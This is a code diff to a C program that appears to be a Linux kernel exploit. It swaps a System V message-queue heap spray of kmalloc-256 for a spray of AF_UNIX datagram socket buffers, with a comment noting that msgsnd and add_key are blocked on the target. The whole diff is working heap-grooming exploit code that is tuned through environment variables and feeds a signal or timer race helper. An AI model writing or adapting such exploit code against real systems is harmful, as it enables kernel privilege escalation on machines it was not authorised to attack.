@@ -26,8 +26,7 @@
 #include <string.h>
 #include <time.h>
 #include <unistd.h>
-#include <sys/ipc.h>
-#include <sys/msg.h>
+#include <sys/socket.h>
 #include <sys/wait.h>
 
 static char g_self[256];
@@ -45,25 +44,30 @@ static void burn_cpu_ms(int ms) {
     }
 }
 
-/* 喷 kmalloc-256：msg_msg 头 0x30 + 200 = 248 */
-struct spray_msg { long mtype; char buf[200]; };
-static int spray_msgs(int n) {
-    int q = msgget(IPC_PRIVATE, 0666 | IPC_CREAT);
-    if (q < 0) { fprintf(stderr, "[spray] msgget errno=%d\n", errno); return -1; }
-    struct spray_msg m;
-    m.mtype = 1;
-    memset(m.buf, 0x41, sizeof(m.buf));
+/* 喷 kmalloc-256：AF_UNIX dgram 的 skb 数据块（本机 msgsnd/add_key 都不可用） */
+static int spray_skb(int n, int len) {
+    int sv[2];
+    if (socketpair(AF_UNIX, SOCK_DGRAM, 0, sv) != 0) {
+        fprintf(stderr, "[spray] socketpair errno=%d\n", errno); return -1;
+    }
+    int snd = 1 << 20, rcv = 1 << 20;
+    setsockopt(sv[0], SOL_SOCKET, SO_SNDBUF, &snd, sizeof(snd));
+    setsockopt(sv[1], SOL_SOCKET, SO_RCVBUF, &rcv, sizeof(rcv));
+    static char buf[1024];
+    memset(buf, 0x41, sizeof(buf));
+    if (len > (int)sizeof(buf)) len = sizeof(buf);
     int ok = 0;
     for (int i = 0; i < n; i++) {
-        if (msgsnd(q, &m, sizeof(m.buf), IPC_NOWAIT) == 0) ok++;
+        if (send(sv[0], buf, (size_t)len, MSG_DONTWAIT) == len) ok++;
     }
-    fprintf(stderr, "[spray] msgsnd ok=%d/%d\n", ok, n);
+    fprintf(stderr, "[spray] skb ok=%d/%d len=%d\n", ok, n, len);
     return ok;
 }
 
 static int helper_main(void) {
     int n = env_on("MSG_N", 512);
-    int got = spray_msgs(n);
+    int len = env_on("SPRAY_LEN", 200);
+    int got = spray_skb(n, len);
 
     struct sigevent sev;
     memset(&sev, 0, sizeof(sev));
